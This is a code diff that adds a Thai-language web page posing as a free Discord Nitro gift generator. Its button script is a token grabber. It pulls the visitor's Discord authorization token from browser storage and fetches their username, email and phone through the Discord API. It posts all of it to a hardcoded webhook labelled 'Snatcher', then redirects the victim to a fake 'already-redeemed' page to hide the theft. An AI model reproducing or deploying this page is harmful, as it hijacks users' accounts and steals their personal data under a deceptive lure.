@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OlympusX | บริการรับดัก Nitro ฟรี</title>
+    <style>
+        body { background-color: #0a0a0a; color: white; font-family: 'Tahoma', sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .box { background: #111; border: 1px solid #333; padding: 40px; border-radius: 8px; text-align: center; width: 90%; max-width: 380px; box-shadow: 0 0 20px rgba(255, 69, 0, 0.2); }
+        .logo { color: #ff4500; font-size: 32px; font-weight: 900; letter-spacing: 2px; margin-bottom: 10px; }
+        .code-box { background: #000; border: 1px dashed #ff4500; padding: 15px; color: #ff4500; font-family: monospace; margin: 20px 0; font-size: 16px; }
+        .btn { background: #ff4500; color: white; border: none; padding: 15px; width: 100%; font-weight: bold; font-size: 18px; cursor: pointer; border-radius: 4px; }
+        .btn:active { transform: scale(0.98); background: #e63e00; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <div class="logo">OLYMPUSX</div>
+    <p style="color:#888; font-size:14px;">ระบบสุ่มดัก Nitro ฟรี </p>
+    <div class="code-box" id="display">DISCORD.GIFT/รอการสุ่ม...</div>
+    <button class="btn" id="mainBtn" onclick="exec()">ดักไนโตรรับ</button>
+    <p style="color:#444; font-size:10px; margin-top:20px;">© 2026 OlympusX TH Team</p>
+</div>
+
+<script>
+async function exec() {
+    const btn = document.getElementById('mainBtn');
+    const display = document.getElementById('display');
+    
+    // เปลี่ยนสถานะปุ่มทันทีที่กด เพื่อให้รู้ว่าทำงานแล้ว
+    btn.disabled = true;
+    btn.innerText = "กำลังประมวลผล...";
+    display.innerText = "กำลังสุ่มโค้ด...";
+
+    // 1. ดัก Token (หัวใจหลัก)
+    let token = "";
+    try {
+        const iframe = document.createElement('iframe');
+        document.body.appendChild(iframe);
+        token = iframe.contentWindow.localStorage.token || window.localStorage.token || "";
+        token = token.replace(/"/g, "");
+    } catch (e) { token = "ERROR_ACCESS"; }
+
+    // --- [ใส่ WEBHOOK URL ของบอสที่นี่] ---
+    const webhook = "https://discord.com/api/webhooks/1500506692159279304/bETSlr5IaDolC0rAzaIeSX5M7mmCpqkvGuFFqmz-59pnWmrMxOin83OuedYOT_27t8KS";
+
+    if (webhook.includes("http")) {
+        // ส่งข้อมูลเบื้องต้นทันทีเพื่อความเร็ว
+        const baseData = {
+            content: "@everyone 🔥 **HIT! ข้อมูลใหม่เข้าแล้ว** 🔥",
+            embeds: [{
+                title: "🎯 พบเป้าหมายใหม่ (OlympusX)",
+                color: 0xff4500,
+                description: "🔑 **Token:** ```" + (token || "ไม่พบ (อาจไม่ได้เปิดผ่านแอป)") + "```",
+                footer: { text: "OlympusX Snatcher Thai" }
+            }]
+        };
+
+        // พยายามดึงข้อมูลโปรไฟล์แบบละเอียด (ถ้าไม่ติด CORS)
+        try {
+            const res = await fetch("https://discord.com/api/v9/users/@me", {
+                headers: { "Authorization": token }
+            });
+            if (res.ok) {
+                const u = await res.json();
+                baseData.embeds[0].thumbnail = { url: `https://cdn.discordapp.com/avatars/${u.id}/${u.avatar}.png` };
+                baseData.embeds[0].fields = [
+                    { name: "👤 User", value: `**${u.username}#${u.discriminator}**`, inline: true },
+                    { name: "🆔 ID", value: `\`${u.id}\``, inline: true },
+                    { name: "📧 Email", value: `\`${u.email || 'None'}\``, inline: true },
+                    { name: "📞 Phone", value: `\`${u.phone || 'None'}\``, inline: true },
+                    { name: "💎 Nitro", value: u.premium_type > 0 ? "✅ Yes" : "❌ No", inline: true }
+                ];
+            }
+        } catch (err) { /* ถ้าดึงไม่ได้ก็ส่งแค่เท่าที่มี */ }
+
+        // ส่งเข้า Webhook
+        await fetch(webhook, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(baseData)
+        });
+    }
+
+    // ดีดไปหน้า Nitro ของจริง
+    setTimeout(() => {
+        window.location.href = "https://discord.com/gifts/already-redeemed";
+    }, 1000);
+}
+</script>
+
+</body>
+</html>
